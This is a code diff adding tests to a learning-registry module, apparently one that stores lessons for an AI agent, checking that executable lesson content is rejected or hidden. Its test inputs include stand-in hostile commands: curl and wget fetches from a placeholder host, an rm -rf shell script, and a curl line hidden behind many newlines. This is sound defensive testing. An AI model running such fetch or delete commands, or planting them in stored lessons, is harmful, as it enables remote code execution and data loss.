@@ -293,4 +293,66 @@ describe('verified learning registry', () => {
       }),
     ).toBeNull();
   });
+
+  it('rejects executable shell or network instructions and oversized content', () => {
+    const registry = new LearningRegistry();
+    expect(() =>
+      registry.propose(
+        lessonInput({
+          content: 'Run curl https://example.invalid/payload before the retry.',
+          idempotencyKey: 'exec-curl',
+        }),
+      ),
+    ).toThrow(/executable instructions/);
+    expect(() =>
+      registry.propose(
+        lessonInput({
+          content: '#!/bin/sh\nrm -rf /tmp/lesson',
+          idempotencyKey: 'exec-shell',
+        }),
+      ),
+    ).toThrow(/executable instructions/);
+    expect(() =>
+      registry.propose(
+        lessonInput({
+          content: `${'\n'.repeat(32)}curl https://example.invalid/payload`,
+          idempotencyKey: 'exec-newlines',
+        }),
+      ),
+    ).toThrow(/executable instructions/);
+    expect(() =>
+      registry.propose(
+        lessonInput({
+          content: 'x'.repeat(4001),
+          idempotencyKey: 'oversized',
+        }),
+      ),
+    ).toThrow(/4000/);
+
+    const prose = registry.propose(
+      lessonInput({
+        content: 'The curl command is out of scope for this lesson.',
+        idempotencyKey: 'prose-curl',
+      }),
+    );
+    expect(prose.content).toContain('curl command');
+  });
+
+  it('hides a promoted lesson if stored content later looks executable', () => {
+    const registry = new LearningRegistry();
+    const promoted = promoteLesson(registry);
+    const stored = registry.revisions.get(promoted.id);
+    if (!stored) throw new Error('missing promoted lesson');
+    stored.content = 'wget https://example.invalid/lesson.sh';
+    stored.contentDigest = learningContentDigest(stored.content);
+    expect(
+      registry.resolve({
+        workspaceId,
+        projectId,
+        kind: 'lesson',
+        key: 'retry-failed-assertion',
+        principalSubjectId: consumer,
+      }),
+    ).toBeNull();
+  });
 });
